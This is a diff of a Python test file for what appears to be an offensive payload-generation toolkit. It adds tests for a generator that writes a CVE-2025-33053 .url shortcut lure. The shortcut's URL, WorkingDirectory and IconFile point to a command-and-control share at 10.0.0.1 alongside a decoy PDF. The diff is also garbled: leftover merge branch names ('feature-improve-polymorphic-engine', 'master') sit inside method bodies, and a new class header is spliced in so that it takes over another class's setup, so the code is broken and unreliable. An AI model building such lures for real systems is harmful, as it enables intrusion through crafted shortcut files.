@@ -9,6 +9,7 @@ from payload_generator import PayloadGenerator
 from svg_payload_generator import SVGPayloadGenerator
 from css_payload_generator import CSSPayloadGenerator
 from exploit_payload_generator import ExploitPayloadGenerator
+from url_payload_generator import URLPayloadGenerator
 
 class TestPayloadGeneratorBase(unittest.TestCase):
     test_output_dir = "./test_payload_output_base"
@@ -62,7 +63,10 @@ class TestPayloadGeneratorBase(unittest.TestCase):
 
         filepath = generator.save_payload(filename, content)
 
+feature-improve-polymorphic-engine
         self.assertEqual(filepath, os.path.abspath(os.path.join(self.test_output_dir, filename)))
+        expected_path = os.path.abspath(os.path.join(self.test_output_dir, filename))
+        self.assertEqual(filepath, expected_path)
         self.assertTrue(os.path.exists(filepath))
         with open(filepath, 'r', encoding='utf-8') as f:
             saved_content = f.read()
@@ -70,6 +74,7 @@ class TestPayloadGeneratorBase(unittest.TestCase):
 
     def test_save_payload_io_error(self):
         """Test save_payload with a non-writable directory (simulated)."""
+ feature-improve-polymorphic-engine
         generator = self.MockImplGenerator(config={'output_dir': self.test_output_dir})
         # Make the directory read-only
         os.chmod(self.test_output_dir, 0o555)
@@ -77,6 +82,18 @@ class TestPayloadGeneratorBase(unittest.TestCase):
             generator.save_payload("test.txt", "content")
         # Change permissions back to writable so tearDown can clean up
         os.chmod(self.test_output_dir, 0o755)
+
+        bad_output_dir_path = os.path.join(self.test_output_dir, "non_writable_dir_sim")
+        os.makedirs(self.test_output_dir, exist_ok=True)
+        with open(bad_output_dir_path, 'w') as f:
+            f.write("I am a file, not a directory.")
+
+        generator = self.MockImplGenerator(config={'output_dir': bad_output_dir_path})
+
+        # Now, trying to save should fail with an IOError because the output dir is a file.
+        with self.assertRaises(IOError):
+            generator.save_payload("test.txt", "some content")
+master
 
 
 class TestSVGPayloadGenerator(unittest.TestCase):
@@ -164,6 +181,10 @@ class TestCSSPayloadGenerator(unittest.TestCase):
 class TestExploitPayloadGenerator(unittest.TestCase):
     test_output_dir = "./test_payload_output_exploit"
 
+
+class TestURLPayloadGenerator(unittest.TestCase):
+    test_output_dir = "./test_payload_output_url"
+
     def setUp(self):
         if os.path.exists(self.test_output_dir):
             shutil.rmtree(self.test_output_dir)
@@ -186,6 +207,27 @@ class TestExploitPayloadGenerator(unittest.TestCase):
             content = f.read()
         self.assertIn("CVE-2025-33053 PoC", content)
         self.assertIn(f'<img src="{callback_url}" />', content)
+    def test_generate_cve_2025_33053_url(self):
+        """Test generating a CVE-2025-33053 .url payload."""
+        generator = URLPayloadGenerator(config={'output_dir': self.test_output_dir})
+        c2_url = "10.0.0.1:8080"
+        decoy_path = "test.pdf"
+        filepath = generator.generate(
+            'cve_2025_33053',
+            params={'c2_url': c2_url, 'decoy_path': decoy_path}
+        )
+
+        self.assertTrue(os.path.exists(filepath))
+        self.assertTrue(filepath.startswith(os.path.abspath(self.test_output_dir)))
+        self.assertTrue(filepath.endswith('.url'))
+
+        with open(filepath, 'r', encoding='utf-8') as f:
+            content = f.read()
+        self.assertIn("[InternetShortcut]", content)
+        self.assertIn(f"URL=file:///\\{c2_url}\\reports\\{decoy_path}", content)
+        self.assertIn(f"WorkingDirectory=\\\\{c2_url}\\reports\\", content)
+        self.assertIn(f"IconFile=\\\\{c2_url}\\reports\\icon.ico", content)
+
 
 if __name__ == '__main__':
     unittest.main()
